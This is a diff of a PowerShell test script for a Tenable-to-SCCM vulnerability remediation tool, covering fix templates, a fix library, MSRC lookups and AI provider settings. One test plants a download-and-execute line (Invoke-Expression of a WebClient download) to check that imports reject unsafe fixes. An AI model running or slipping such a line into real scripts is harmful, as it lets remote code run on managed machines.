@@ -36,6 +36,8 @@ foreach ($f in Get-ChildItem -LiteralPath $root -Filter *.ps1) {
 . (Join-Path $root 'SccmCore.ps1')
 $script:VulnStatePath = Join-Path $tmp 'vulnerabilities.json'
 $script:VulnRunsPath = Join-Path $tmp 'remediation.json'
+$script:VulnLibraryPath = Join-Path $tmp 'fix-library'; $script:AiSettingsPath = Join-Path $tmp 'ai-settings.json'
+$script:ClaudeKeyPath = Join-Path $tmp 'claude-api.key'; $script:ClaudeSettingsPath = Join-Path $tmp 'claude-api.json'
 Check 'TenableCore loaded by SccmExtras' ([bool](Get-Command Import-TenableReport -ErrorAction SilentlyContinue))
 Check 'Vuln actions are SCCM actions' (@('VulnMatch', 'VulnDeploy', 'VulnStatus', 'VulnPromote' | Where-Object { $script:SccmExtraActions -notcontains $_ }).Count -eq 0)
 
@@ -66,14 +68,93 @@ Check 'Firefox < 128 -> deploy the newest Firefox in SCCM' ($fx['201234'].Type -
 Check '7-Zip < 24.07 with only 23.01 in SCCM -> Medium, publish first' ($fx['205555'].Type -eq 'App upgrade' -and -not $fx['205555'].App -and $fx['205555'].Confidence -eq 'Medium')
 Check 'Tomcat (not a tool product) -> Needs review' ($fx['200001'].Type -eq 'App upgrade' -and $fx['200001'].AppPattern -eq 'Apache Tomcat*' -and $fx['200001'].Confidence -eq 'Needs review') "got $($fx['200001'].AppPattern)"
 Check 'Unknown vulnerability -> Manual' ($fx['99999'].Type -eq 'Manual')
+Check "fix templates: at least 27 ($($script:VulnTemplates.Count))" ($script:VulnTemplates.Count -ge 27)
+Check 'fix templates: keys are unique' (@($script:VulnTemplates | ForEach-Object { $_.Key } | Select-Object -Unique).Count -eq $script:VulnTemplates.Count)
+foreach ($c in @(@('99001', 'LLMNR Enabled', 'llmnr'), @('58453', 'Terminal Services Doesn''t Use Network Level Authentication (NLA) Only', 'rdp-nla'),
+                 @('57690', 'Terminal Services Encryption Level is Medium or Low', 'rdp-encryption'), @('132101', 'Windows Speculative Execution Configuration Check', 'spectre'),
+                 @('26928', 'SSL Weak Cipher Suites Supported', 'weak-ciphers'), @('26920', 'Microsoft Windows SMB NULL Session Authentication', 'null-session'),
+                 @('99002', 'Microsoft Windows PowerShell 2.0 Enabled', 'powershell-v2'), @('99003', 'SSL/TLS Diffie-Hellman Modulus <= 1024 Bits (Logjam)', 'dh-weak'),
+                 @('99004', 'WDigest Clear-Text Credentials', 'wdigest'), @('99005', 'Microsoft Windows LM / NTLMv1 Authentication Enabled', 'ntlmv1'))) {
+    $f = Find-VulnFix ([pscustomobject]@{ PluginId = $c[0]; Name = $c[1]; Solution = ''; Synopsis = '' })
+    $want = @($script:VulnTemplates | Where-Object Key -eq $c[2])[0].Action
+    Check "template match: '$($c[1])' -> $($c[2])" ($f.Action -eq $want -and $f.Confidence -eq 'High') "got '$($f.Action)'"
+}
 foreach ($t in $script:VulnTemplates) {
     Check "template $($t.Key): scripts pass the safety check" (-not @(Test-VulnScript $t.Detect).Count -and -not @(Test-VulnScript $t.Fix).Count) ((@(Test-VulnScript $t.Detect) + @(Test-VulnScript $t.Fix)) -join ' | ')
+}
+
+# 4b. Your own fix library: save, used first by Find-VulnFix, export and import (with the safety check).
+$libFix = [pscustomobject]@{ PluginId = '99999'; Type = 'Script'; Action = 'Run the vendor fix'; Detect = "if (`$true) { 'AFFECTED'; exit 1 }"; Fix = "Set-ItemProperty -Path 'HKLM:\SOFTWARE\Vendor' -Name Safe -Value 1`nexit 0"; Kbs = @(); Reboot = $false; Note = 'from a colleague'; Source = 'AI chat (pasted)' }
+$file = Save-VulnLibraryEntry $libFix $by['99999']
+Check 'library: fix saved as a JSON file' ((Test-Path -LiteralPath $file) -and $file -like '*plugin-99999.json')
+$f2 = Find-VulnFix $by['99999'] $prods $apps
+Check 'library: the saved fix is used first (High, Your fix library)' ($f2.Type -eq 'Script' -and $f2.Source -eq 'Your fix library' -and $f2.Confidence -eq 'High' -and $f2.Fix -match 'Vendor') "$($f2.Type) $($f2.Source)"
+$e = $null; try { $null = Save-VulnLibraryEntry ([pscustomobject]@{ PluginId = '1'; Type = 'Script'; Detect = 'x'; Fix = 'Restart-Computer -Force'; Kbs = @() }) ([pscustomobject]@{ PluginId = '1'; Name = 'bad' }) } catch { $e = $_.Exception.Message }
+Check 'library: a fix with a blocked command is not saved' ($e -match 'restarts') $e
+$e = $null; try { $null = Save-VulnLibraryEntry $fx['201234'] $by['201234'] } catch { $e = $_.Exception.Message }
+Check 'library: app upgrades are not saved' ($e -match 'automatically') $e
+$exp = Join-Path $tmp 'shared-library.json'
+$n = Export-VulnLibrary $exp @{ '57608' = [pscustomobject]@{ PluginId = '57608'; Name = 'SMB Signing not required'; Status = 'Approved'; Fix = $fx['57608'] }; '1' = [pscustomobject]@{ Status = 'Rejected'; Fix = $libFix } }
+$ej = Get-Content -LiteralPath $exp -Raw
+Check 'library: export has the library and the approved fixes only' ($n -eq 2 -and $ej -match 'plugin-57608' -and $ej -match 'plugin-99999' -and $ej -notmatch '10\.1\.1\.') "count $n"
+$j = $ej | ConvertFrom-Json
+$j.Fixes += [pscustomobject]@{ Key = 'evil'; Ids = @('5'); Type = 'Script'; Action = 'x'; Detect = "'x'; exit 1"; Fix = "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://x')"; Kbs = @() }
+$j | ConvertTo-Json -Depth 6 | Set-Content -LiteralPath $exp -Encoding UTF8
+$script:VulnLibraryPath = Join-Path $tmp 'fix-library-2'
+$imp = Import-VulnLibrary $exp
+Check 'library: import keeps the good fixes and skips unsafe ones' ($imp.Imported -eq 2 -and @($imp.Skipped).Count -eq 1 -and $imp.Skipped[0] -match '^evil') "$($imp.Imported) / $($imp.Skipped -join ' | ')"
+Check 'library: imported fix is found' ((Find-VulnFix $by['57608']).Source -eq 'Your fix library')
+$bad = Join-Path $tmp 'not-a-library.json'; '{"hello":1}' | Set-Content -LiteralPath $bad
+$e = $null; try { $null = Import-VulnLibrary $bad } catch { $e = $_.Exception.Message }
+Check 'library: a foreign file is refused' ($e -match 'not a fix library') $e
+$script:VulnLibraryPath = Join-Path $tmp 'fix-library-empty'
+Check 'library: empty library = built-in fixes again' ((Find-VulnFix $by['57608']).Source -eq 'Built-in')
+
+# 4c. Microsoft lookup by CVE (MSRC), simulated, then live when this PC can reach api.msrc.microsoft.com.
+function Invoke-RestMethod {
+    param($Uri, $Headers, [switch]$UseBasicParsing, $TimeoutSec)
+    $script:MsrcCalls++
+    if ($Uri -match "updates\('CVE-2024-0001'\)") { return [pscustomobject]@{ value = @([pscustomobject]@{ ID = '2024-Jan' }) } }
+    if ($Uri -match "updates\(") { return [pscustomobject]@{ value = @() } }
+    if ($Uri -match 'cvrf/2024-Jan') {
+        return [pscustomobject]@{ ProductTree = [pscustomobject]@{ FullProductName = @([pscustomobject]@{ ProductID = '1'; Value = 'Windows 11 Version 23H2 for x64-based Systems' }, [pscustomobject]@{ ProductID = '2'; Value = 'Windows Server 2022' }) }
+            Vulnerability = @([pscustomobject]@{ CVE = 'CVE-2024-0001'; Remediations = @(
+                [pscustomobject]@{ Type = 2; Description = [pscustomobject]@{ Value = '5034123' }; ProductID = @('1'); FixedBuild = '10.0.22631.3007' },
+                [pscustomobject]@{ Type = 2; Description = [pscustomobject]@{ Value = '5034129' }; ProductID = @('2'); FixedBuild = '10.0.20348.2227' },
+                [pscustomobject]@{ Type = 5; Description = [pscustomobject]@{ Value = 'Release Notes' }; ProductID = @('2') }) }) }
+    }
+    throw "unexpected $Uri"
+}
+$script:MsrcCalls = 0; $script:MsrcDocs = @{}
+$mv = [pscustomobject]@{ PluginId = '190000'; Name = 'Windows Server 2022 vulnerability'; CveText = 'CVE-2024-0001, CVE-2099-9999' }
+$mf = Find-MsrcFix $mv
+Check 'MSRC: CVE -> Windows update with the KBs, Windows Server first' ($mf.Type -eq 'Windows update' -and $mf.Kbs[0] -eq '5034129' -and @($mf.Kbs) -contains '5034123' -and $mf.Source -eq 'Microsoft (MSRC)') "$($mf.Kbs -join ',')"
+Check 'MSRC: detection uses the fixed builds' ($mf.Detect -match '10\.0\.20348\.2227' -and $mf.Detect -match '10\.0\.22631\.3007')
+Check 'MSRC: unknown CVE listed as not Microsoft' (@($mf.Sources | Where-Object { $_.Source -eq 'Not Microsoft' -and $_.Detail -match 'CVE-2099-9999' }).Count -eq 1)
+$c0 = $script:MsrcCalls; $null = Find-MsrcFix $mv
+Check 'MSRC: the monthly document is read once (cache)' ($script:MsrcCalls - $c0 -eq 2) "calls $($script:MsrcCalls - $c0)"
+$e = $null; try { $null = Find-MsrcFix ([pscustomobject]@{ PluginId = '1'; Name = 'Apache thing'; CveText = 'CVE-2099-1111' }) } catch { $e = $_.Exception.Message }
+Check 'MSRC: a non-Microsoft CVE gives a clear message' ($e -match 'not a Microsoft product') $e
+$e = $null; try { $null = Find-MsrcFix ([pscustomobject]@{ PluginId = '1'; Name = 'No CVE'; CveText = '' }) } catch { $e = $_.Exception.Message }
+Check 'MSRC: no CVE = clear message' ($e -match 'no CVE') $e
+Check 'MSRC: detection passes the safety check' (-not @(Test-VulnScript $mf.Detect).Count)
+$cv = Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+$b = "10.0.$($cv.CurrentBuildNumber)"
+$r1 = Invoke-Ps (New-MsrcDetect @('9999999') @("$b.$([int]$cv.UBR + 1)")); $r2 = Invoke-Ps (New-MsrcDetect @('9999999') @("$b.$([int]$cv.UBR)")); $r3 = Invoke-Ps (New-MsrcDetect @('9999999') @('10.0.1.1'))
+Check "MSRC detect on this PC ($b.$($cv.UBR)): newer fixed build = affected, same = not, other OS = KB check" ($r1.Code -eq 1 -and $r2.Code -eq 0 -and $r3.Code -eq 1) "$($r1.Code) $($r1.Out) / $($r2.Code) $($r2.Out) / $($r3.Code)"
+Remove-Item function:Invoke-RestMethod
+$script:MsrcDocs = @{}
+try {
+    $live = Find-MsrcFix ([pscustomobject]@{ PluginId = '205000'; Name = 'Windows TCP/IP RCE'; CveText = 'CVE-2024-38063' })
+    Check "MSRC live: CVE-2024-38063 -> $(@($live.Kbs).Count) KBs from Microsoft" (@($live.Kbs).Count -ge 5 -and $live.Detect -match '10\.0\.20348\.') (($live.Kbs | Select-Object -First 5) -join ',')
+} catch {
+    if ($_.Exception.Message -match 'could not be reached') { Say "SKIP  MSRC live (no internet to api.msrc.microsoft.com): $($_.Exception.Message)" } else { Check 'MSRC live' $false $_.Exception.Message }
 }
 
 # 5. Templates for real, in a registry sandbox: detect = affected, fix, detect = not affected.
 $sandbox = { param([string]$s) $s.Replace("OpenBaseKey('LocalMachine', 'Registry64').OpenSubKey(`$Key)", "OpenBaseKey('CurrentUser', 'Registry64').OpenSubKey('SOFTWARE\CPT-Test\' + `$Key)").Replace("OpenBaseKey('LocalMachine', 'Registry64').CreateSubKey(`$Key)", "OpenBaseKey('CurrentUser', 'Registry64').CreateSubKey('SOFTWARE\CPT-Test\' + `$Key)") }
 try {
-    foreach ($k in 'smb-signing', 'wintrust', 'tls-legacy', 'ssl-legacy', 'sweet32', 'rc4') {
+    foreach ($k in 'smb-signing', 'wintrust', 'tls-legacy', 'ssl-legacy', 'sweet32', 'rc4', 'llmnr', 'wdigest', 'ntlmv1', 'null-session', 'spectre', 'printnightmare', 'rdp-nla', 'rdp-encryption', 'dh-weak', 'dotnet-tls', 'autorun', 'smbghost', 'weak-ciphers') {
         $t = @($script:VulnTemplates | Where-Object Key -eq $k)[0]
         $d = & $sandbox $t.Detect; $f = & $sandbox $t.Fix
         if ($d -match 'LocalMachine' -or $f -match 'LocalMachine') { Check "sandbox $k" $false 'the script still writes to HKLM'; continue }
@@ -85,7 +166,7 @@ try {
 Check 'sandbox key removed' (-not (Test-Path 'HKCU:\SOFTWARE\CPT-Test'))
 
 # Read-only detections on this PC (exit 0 or 1, no error).
-foreach ($k in 'unquoted-path', 'smbv1', 'smb-signing', 'tls-legacy') {
+foreach ($k in 'unquoted-path', 'smbv1', 'smb-signing', 'tls-legacy', 'netbios', 'powershell-v2', 'ldap-signing', 'sigred') {
     $r = Invoke-Ps (@($script:VulnTemplates | Where-Object Key -eq $k)[0].Detect)
     Check "detect $k runs on this PC (exit $($r.Code): $($r.Out))" ($r.Code -in 0, 1) $r.Out
 }
@@ -219,6 +300,63 @@ $cs = Get-ClaudeSettings
 Check 'AI: model and web search setting saved' ($cs.Model -eq 'claude-sonnet-5-5' -and -not $cs.WebSearch)
 $aiFix = $ai
 
+# 9c. ChatGPT, Gemini and Ollama with the HTTP call simulated; keys and settings per provider.
+$script:HttpCalls = New-Object System.Collections.Generic.List[object]
+$script:HttpReplies = New-Object System.Collections.Queue
+function Invoke-AiHttp([string]$Provider, [string]$Uri, [hashtable]$Headers, $Body, [string]$Method = 'Post', [int]$TimeoutSec = 600) {
+    $script:HttpCalls.Add([pscustomobject]@{ Provider = $Provider; Uri = $Uri; Headers = $Headers; Body = $(if ($null -ne $Body) { $Body | ConvertTo-Json -Depth 30 -Compress } else { '' }) })
+    $script:HttpReplies.Dequeue()
+}
+$aiS = Get-AiSettings
+Check 'AI providers: default is Claude, all four listed' ($aiS.Provider -eq 'Claude' -and @($script:AiProviders.Keys).Count -eq 4)
+$aiS.Provider = 'OpenAI'
+$script:HttpReplies.Enqueue([pscustomobject]@{ model = 'gpt-6.2-astra'; status = 'completed'; usage = [pscustomobject]@{ input_tokens = 50; output_tokens = 60 }
+    output = @([pscustomobject]@{ type = 'web_search_call' }, [pscustomobject]@{ type = 'message'; content = @([pscustomobject]@{ type = 'output_text'; text = $good; annotations = @([pscustomobject]@{ type = 'url_citation'; url = 'https://openai.example/kb' }) }) }) })
+$o = Invoke-AiVulnFix $by['57608'] $aiS 'sk-openai'
+$c = $script:HttpCalls[-1]; $cb = $c.Body | ConvertFrom-Json
+Check 'ChatGPT: scripts read, source and citation listed' ($o.Fix -match 'Set-ItemProperty' -and $o.Source -eq 'ChatGPT (API)' -and $o.Confidence -eq 'Needs review' -and @($o.Sources | Where-Object Detail -eq 'https://openai.example/kb').Count -eq 1 -and $o.Sources[0].Detail -match '50 input') (($o.Sources | ForEach-Object Detail) -join ' | ')
+Check 'ChatGPT: Responses API with bearer key, model and web search' ($c.Uri -eq 'https://api.openai.com/v1/responses' -and $c.Headers.Authorization -eq 'Bearer sk-openai' -and $cb.model -eq $aiS.Models.OpenAI -and @($cb.tools).type -contains 'web_search')
+Check 'ChatGPT: no IP address or host name is sent' ($c.Body -notmatch '10\.1\.1\.' -and $c.Body -notmatch 'contoso\.local')
+$script:HttpReplies.Enqueue([pscustomobject]@{ status = 'completed'; output = @([pscustomobject]@{ type = 'message'; content = @([pscustomobject]@{ type = 'refusal'; refusal = 'cannot help' }) }) })
+$e = $null; try { $null = Invoke-AiVulnFix $by['57608'] $aiS 'k' } catch { $e = $_.Exception.Message }
+Check 'ChatGPT: a refusal is reported' ($e -match 'declined') $e
+$e = $null; try { $null = Invoke-AiVulnFix $by['57608'] $aiS '' } catch { $e = $_.Exception.Message }
+Check 'ChatGPT: no key = clear message' ($e -match 'No ChatGPT') $e
+$aiS.Provider = 'Gemini'
+$script:HttpReplies.Enqueue([pscustomobject]@{ candidates = @([pscustomobject]@{ finishReason = 'STOP'; content = [pscustomobject]@{ parts = @([pscustomobject]@{ text = $good }) }
+    groundingMetadata = [pscustomobject]@{ groundingChunks = @([pscustomobject]@{ web = [pscustomobject]@{ uri = 'https://gemini.example/src' } }) } }); usageMetadata = [pscustomobject]@{ promptTokenCount = 10; candidatesTokenCount = 20 } })
+$g = Invoke-AiVulnFix $by['57608'] $aiS 'gm-key'
+$c = $script:HttpCalls[-1]; $cb = $c.Body | ConvertFrom-Json
+Check 'Gemini: scripts read, grounding source listed' ($g.Detect -match 'exit 1' -and $g.Source -eq 'Gemini (API)' -and @($g.Sources | Where-Object Detail -eq 'https://gemini.example/src').Count -eq 1)
+Check 'Gemini: generateContent with key header and Google Search' ($c.Uri -like "*/v1beta/models/$($aiS.Models.Gemini):generateContent" -and $c.Headers['x-goog-api-key'] -eq 'gm-key' -and $c.Body -match 'google_search' -and $cb.contents[0].parts[0].text -match 'SMB Signing')
+$script:HttpReplies.Enqueue([pscustomobject]@{ candidates = @([pscustomobject]@{ finishReason = 'SAFETY'; content = $null }) })
+$e = $null; try { $null = Invoke-AiVulnFix $by['57608'] $aiS 'k' } catch { $e = $_.Exception.Message }
+Check 'Gemini: a blocked answer is reported' ($e -match 'declined' -and $e -match 'SAFETY') $e
+$aiS.Provider = 'Ollama'
+$script:HttpReplies.Enqueue([pscustomobject]@{ model = 'llama3.1'; message = [pscustomobject]@{ role = 'assistant'; content = $good } })
+$l = Invoke-AiVulnFix $by['57608'] $aiS ''
+$c = $script:HttpCalls[-1]
+Check 'Ollama: works without a key, on this PC' ($l.Fix -match 'Set-ItemProperty' -and $l.Source -eq 'Local AI (Ollama) (API)' -and $c.Uri -eq 'http://localhost:11434/api/chat' -and $c.Headers.Count -eq 0 -and $l.Sources[0].Detail -match 'no web search')
+$script:HttpReplies.Enqueue([pscustomobject]@{ data = @([pscustomobject]@{ id = 'gpt-6.2-astra' }, [pscustomobject]@{ id = 'whisper-1' }, [pscustomobject]@{ id = 'gpt-6.2-sol' }, [pscustomobject]@{ id = 'gpt-realtime' }) })
+$ml = @(Get-AiModelList 'OpenAI' 'k' $aiS)
+Check 'model list: ChatGPT text models only' ($ml -contains 'gpt-6.2-astra' -and $ml -contains 'gpt-6.2-sol' -and $ml -notcontains 'whisper-1' -and $ml -notcontains 'gpt-realtime') ($ml -join ',')
+$script:HttpReplies.Enqueue([pscustomobject]@{ models = @([pscustomobject]@{ name = 'models/gemini-4-hydrogen'; supportedGenerationMethods = @('generateContent', 'countTokens') }, [pscustomobject]@{ name = 'models/text-embedding-005'; supportedGenerationMethods = @('embedContent') }) })
+$ml = @(Get-AiModelList 'Gemini' 'k' $aiS)
+Check 'model list: Gemini generateContent models only' ($ml.Count -eq 1 -and $ml[0] -eq 'gemini-4-hydrogen') ($ml -join ',')
+$envO = $env:OPENAI_API_KEY; $env:OPENAI_API_KEY = $null
+Save-AiApiKey 'OpenAI' 'sk-openai-test-123'
+Check 'keys: ChatGPT key stored encrypted in its own file' ((Get-AiApiKey 'OpenAI') -eq 'sk-openai-test-123' -and (Test-Path (Join-Path $tmp 'openai-api.key')) -and (Get-Content (Join-Path $tmp 'openai-api.key') -Raw) -notmatch 'sk-openai')
+Check 'keys: the Claude key is separate' ((Get-AiApiKey 'Claude') -ne 'sk-openai-test-123')
+Remove-AiApiKey 'OpenAI'
+Check 'keys: ChatGPT key removed' (-not (Get-AiApiKey 'OpenAI'))
+$env:OPENAI_API_KEY = $envO
+$aiS.Provider = 'Gemini'; $aiS.Models.Gemini = 'gemini-test-model'; $aiS.Models.Claude = 'claude-sonnet-5-5'; $aiS.WebSearch = $false
+Save-AiSettings $aiS
+$back = Get-AiSettings
+Check 'settings: provider, model per provider and web search saved' ($back.Provider -eq 'Gemini' -and $back.Models.Gemini -eq 'gemini-test-model' -and -not $back.WebSearch -and (Get-ClaudeSettings).Model -eq 'claude-sonnet-5-5')
+Remove-Item -LiteralPath $script:AiSettingsPath, $script:ClaudeSettingsPath -ErrorAction SilentlyContinue
+Check 'settings: back to the defaults' ((Get-AiSettings).Provider -eq 'Claude')
+
 # 10. The window.
 . (Join-Path $root 'PatchingCore.ps1'); . (Join-Path $root 'SccmCore.ps1')   # real functions again
 $script:VulnStatePath = Join-Path $tmp 'vulnerabilities.json'; $script:VulnRunsPath = Join-Path $tmp 'remediation.json'
@@ -239,6 +377,8 @@ try {
     . (Join-Path $root 'SccmPublisher-GUI.ps1') -HostPage $page
     $script:VulnStatePath = Join-Path $tmp 'vulnerabilities.json'; $script:VulnRunsPath = Join-Path $tmp 'remediation.json'
     $script:ClaudeKeyPath = Join-Path $tmp 'claude-api.key'; $script:ClaudeSettingsPath = Join-Path $tmp 'claude-api.json'
+    $script:VulnLibraryPath = Join-Path $tmp 'fix-library-gui'; $script:AiSettingsPath = Join-Path $tmp 'ai-settings.json'
+    Remove-Item -LiteralPath $script:AiSettingsPath, $script:ClaudeSettingsPath -ErrorAction SilentlyContinue
     Check 'Vulnerabilities button is on the tab' ($btnVuln.Parent -eq $form -and $btnVuln.Text -eq 'Vulnerabilities (Tenable)...')
     $row = @($script:ExtraButtons | Sort-Object Left)
     $overlap = @(for ($i = 1; $i -lt $row.Count; $i++) { if ($row[$i].Left -lt $row[$i - 1].Right) { $row[$i].Text } })
@@ -249,10 +389,17 @@ try {
     $script:VulnNoConfirm = $true
     $script:DialogProbe = {
         param($dlg, $name)
-        if ($name -eq 'claudeapi') {
+        if ($name -eq 'aisettings') {
             $dlg.StartPosition = 'Manual'; $dlg.Location = New-Object Drawing.Point(-3000, 0); $dlg.Show(); [Windows.Forms.Application]::DoEvents()
-            Check 'Claude API window opens with the model list' ($script:ClaudeDlg.Model.Items.Count -eq 3)
-            Save-Shot $dlg 'tenable-claude-api.png'; $dlg.Close(); $dlg.Dispose(); return
+            $D = $script:AiDlg
+            Check 'AI settings: 4 providers, Claude first with its models' ($D.Prov.Items.Count -eq 4 -and $D.Current -eq 'Claude' -and $D.Model.Items.Count -eq 3 -and $D.Model.Text -eq 'claude-opus-5-5') "$($D.Prov.Items.Count) $($D.Current) $($D.Model.Text)"
+            $D.Prov.SelectedIndex = 1; [Windows.Forms.Application]::DoEvents()
+            Check 'AI settings: ChatGPT shows its own model and key box' ($D.Current -eq 'OpenAI' -and $D.Model.Text -eq $script:AiProviders.OpenAI.Models[0] -and $D.Key.Visible)
+            Save-Shot $dlg 'tenable-ai-settings.png'
+            $D.Prov.SelectedIndex = 3; [Windows.Forms.Application]::DoEvents()
+            Check 'AI settings: Ollama needs no key (address box instead)' ($D.Current -eq 'Ollama' -and -not $D.Key.Visible -and $D.Url.Visible -and $D.Url.Text -eq 'http://localhost:11434')
+            Save-Shot $dlg 'tenable-ai-ollama.png'
+            $dlg.Close(); $dlg.Dispose(); return
         }
         $T = $script:VulnDlg
         $dlg.StartPosition = 'Manual'; $dlg.Location = New-Object Drawing.Point(-3000, 0)
@@ -268,13 +415,23 @@ try {
         $T.Approve.PerformClick(); [Windows.Forms.Application]::DoEvents()
         $smb = @($T.Lv.Items | Where-Object { $_.Text -eq '57608' })[0]   # the list is rebuilt after approval
         Check 'dialog: approval saved' ((Read-VulnState)['57608'].Status -eq 'Approved' -and $smb.SubItems[7].Text -eq 'Approved')
+        $T.Lv.SelectedItems.Clear(); $smb.Selected = $true; [Windows.Forms.Application]::DoEvents()
+        $T.LibMenu.Items[0].PerformClick(); [Windows.Forms.Application]::DoEvents()
+        Check 'dialog: approved fix saved to the fix library' ((Test-Path (Join-Path $script:VulnLibraryPath 'plugin-57608.json')) -and $T.Note.Text -match 'Saved to your fix library') $T.Note.Text
+        Check 'dialog: copy prompt menu has ChatGPT, Gemini, Claude, Copilot and copy only' ($T.PromptMenu.Items.Count -eq 6 -and $T.PromptMenu.Items[0].Text -eq 'Copy and open ChatGPT') (($T.PromptMenu.Items | ForEach-Object Text) -join ', ')
+        Check 'dialog: fix library menu has 4 entries' ($T.LibMenu.Items.Count -eq 4)
+        $btns = @($T.TestHere, $T.Prompt, $T.Paste, $T.Check, $T.Reset, $T.MsLookup, $T.AskAi, $T.Reject, $T.Approve)
+        $ov = @(for ($i = 1; $i -lt $btns.Count; $i++) { if ($btns[$i].Left -lt $btns[$i - 1].Right) { $btns[$i].Text } })
+        Check 'dialog: tab 1 buttons do not overlap and fit' (-not $ov -and $btns[-1].Right -le $T.Lv.Right) ($ov -join ', ')
+        & $script:VulnCopyPrompt ''
+        Check 'dialog: Copy only puts the prompt on the clipboard (no IPs)' ([Windows.Forms.Clipboard]::GetText() -match 'SMB Signing' -and [Windows.Forms.Clipboard]::GetText() -notmatch '10\.1\.1\.')
         $tom = @($T.Lv.Items | Where-Object { $_.Text -eq '200001' })[0]; $T.Lv.SelectedItems.Clear(); $tom.Selected = $true; [Windows.Forms.Application]::DoEvents()
         Check 'dialog: app upgrade without a package shows read-only fix' ($T.Fix.ReadOnly)
         $man = @($T.Lv.Items | Where-Object { $_.Text -eq '99999' })[0]; $T.Lv.SelectedItems.Clear(); $man.Selected = $true; [Windows.Forms.Application]::DoEvents()
         [Windows.Forms.Clipboard]::SetText($answer); $T.Paste.PerformClick(); [Windows.Forms.Application]::DoEvents()
         Check 'dialog: pasted answer fills the scripts' ($T.Detect.Text -match 'exit 1' -and $T.Fix.Text -match 'Set-ItemProperty')
         $T.Approve.PerformClick(); [Windows.Forms.Application]::DoEvents()
-        Check 'dialog: pasted fix approved as a script from Claude' ((Read-VulnState)['99999'].Fix.Source -eq 'Claude (pasted)' -and (Read-VulnState)['99999'].Fix.Type -eq 'Script')
+        Check 'dialog: pasted fix approved as a script from the AI chat' ((Read-VulnState)['99999'].Fix.Source -eq 'AI chat (pasted)' -and (Read-VulnState)['99999'].Fix.Type -eq 'Script')
         & $script:VulnApplyAi '200001' $aiFix
         $tom = @($T.Lv.Items | Where-Object { $_.Text -eq '200001' })[0]; $T.Lv.SelectedItems.Clear(); $tom.Selected = $true; [Windows.Forms.Application]::DoEvents()
         Check 'dialog: Claude fix shown for review (editable, Needs review)' (-not $T.Fix.ReadOnly -and $T.Fix.Text -match 'Set-ItemProperty' -and $T.Action.Text -match 'Claude' -and $tom.SubItems[6].Text -eq 'Needs review' -and $T.Sources.Text -match 'vendor.example.com')
@@ -305,7 +462,7 @@ try {
         $dlg.Close(); $dlg.Dispose()
     }
     Show-VulnerabilitiesDialog
-    Show-ClaudeApiDialog
+    Show-AiSettingsDialog
 } catch {
     $script:fail++; Say "FAIL  GUI: $($_.Exception.Message) at $($_.InvocationInfo.ScriptName):$($_.InvocationInfo.ScriptLineNumber)"
 } finally { try { $host1.Close() } catch { } }
